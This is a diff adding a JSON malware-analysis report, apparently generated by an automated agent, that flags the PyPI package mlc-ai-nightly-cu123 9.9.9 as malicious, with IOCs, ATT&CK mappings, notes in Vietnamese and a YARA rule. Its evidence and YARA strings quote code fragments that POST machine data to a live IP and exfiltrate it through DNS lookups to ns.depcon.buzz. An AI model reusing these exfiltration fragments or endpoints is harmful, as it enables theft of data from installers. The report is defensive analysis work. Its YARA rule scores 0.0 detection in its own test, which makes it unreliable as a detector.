@@ -1,0 +1,182 @@
+{
+  "package": {
+    "name": "mlc-ai-nightly-cu123",
+    "version": "9.9.9",
+    "sha256": "cb8e4dcfca8ee626b8c0d18d0e89ee84f9da0171040e0e84913479fc13c2b23f",
+    "files_count": 12
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "byted_dast",
+    "behavior_type": "",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-11-08-uuss-v912.6",
+      "giống mẫu 2024-11-07-e3po-v912.6",
+      "giống mẫu 2024-11-06-bytesp-v99.7"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Gửi thông tin máy và chạy lệnh hệ thống tới địa chỉ IOC.",
+      "evidence": {
+        "tool": "read_file",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55,
+        "snippet": "req = urllib.request.Request(\"http://64.23.141.119:8080/z\", data=b64encode(data), method=\"POST\")"
+      },
+      "evidence_ids": [
+        "E9",
+        "E10",
+        "E11"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://64.23.141.119:8080/z",
+      "evidence": {
+        "tool": "read_file",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55
+      }
+    },
+    {
+      "type": "ip",
+      "value": "64.23.141.119",
+      "evidence": {
+        "tool": "read_file",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "domain",
+      "value": "ns.depcon.buzz",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 51
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass PostInstallScript (dòng 6) chạy mã khi cài gói PyPI mlc-ai-nightly-cu123==9.9.9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "static_facts: rule T1041 tại src/pipofftheoldblock/run.py:13",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1048.003",
+      "name": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted Non-C2 Protocol",
+      "evidence": "static_facts: rule T1048.003 tại src/pipofftheoldblock/run.py:51",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:7",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "static_facts: rule T1082 tại src/pipofftheoldblock/run.py:12",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1552.001",
+      "name": "Unsecured Credentials: Credentials In Files",
+      "evidence": "static_facts: rule T1552.001 tại src/pipofftheoldblock/run.py:24",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_byted_dast\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"cb8e4dcfca8ee626b8c0d18d0e89ee84f9da0171040e0e84913479fc13c2b23f\"\n        package = \"mlc-ai-nightly-cu123==9.9.9\"\n        behavior = \"\"\n    strings:\n        $ioc0 = \"64.23.141.119\" ascii wide nocase\n        $ioc0_b64 = \"64.23.141.119\" base64\n        $ioc1 = \"ns.depcon.buzz\" ascii wide nocase\n        $ioc1_b64 = \"ns.depcon.buzz\" base64\n        $near0 = \"req = urllib.request.Request(\\\"http://64.23.141.119:8080/z\\\", data\" ascii\n        $near1 = \"with urllib.request.urlopen(req):\" ascii\n        $near2 = \"except socket.gaierror:\" ascii\n        $near3 = \"socket.gethostbyname(p + \\\".ns.depcon.buzz\\\")\" ascii\n        $near4 = \"for p in parts:\" ascii\n        $near5 = \"result = subprocess.run(command, text=True, capture_output=True,\" ascii\n        $near6 = \"parts.append(prefix + hex(j)[2:] + \\\"-\\\" + segment)\" ascii\n        $near7 = \"segment = b32encode(data[i : i + 35]).decode().strip(\\\"=\\\")\" ascii\n        $near8 = \"while i < len(data):\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 7 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 6,
+    "tool_calls": 6,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 19114,
+    "seconds": 27.0,
+    "ram_peak_mb": 459.6,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 6,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 1,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": true,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "verify_targets": 1,
+    "verify": "before_final",
+    "verdict_before_check": "malicious",
+    "model_verdict": "malicious",
+    "floor_reasons": [],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 24,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 4,
+      "family_filter": "byted_dast",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 776
+    },
+    "package_subdir": "tmp/tmp6fqc0oq5/mlc-ai-nightly-cu123/mlc_ai_nightly_cu123-9.9.9"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261231_005906_261234_2025-01-19-mlc-ai-nightly-cu123-v9.9.9.jsonl"
+}
